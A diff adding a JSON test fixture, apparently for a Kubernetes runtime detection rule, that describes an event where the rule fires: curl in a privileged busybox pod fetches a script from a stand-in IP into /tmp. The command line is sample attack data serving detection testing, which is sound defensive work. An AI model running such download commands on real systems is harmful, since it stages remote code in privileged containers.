@@ -1,0 +1,21 @@
+{
+  "rule": "KS-RT-002",
+  "case": "fires",
+  "description": "curl downloading a script in a privileged workload",
+  "event": {
+    "origin": "runtime",
+    "namespace": "batch",
+    "pod": "legacy-batch-7d9f-xk2lp",
+    "workload_kind": "Deployment",
+    "workload_name": "legacy-batch",
+    "container_name": "app",
+    "image": "busybox:1.38.0",
+    "container_id": "45baa29390b3",
+    "enrichment_status": "enriched",
+    "workload_privileged": true,
+    "rule": "Launch Suspicious Network Tool in Container",
+    "proc_name": "curl",
+    "proc_cmdline": "curl http://203.0.113.7:8080/tool.sh -o /tmp/tool.sh"
+  },
+  "score": 55
+}
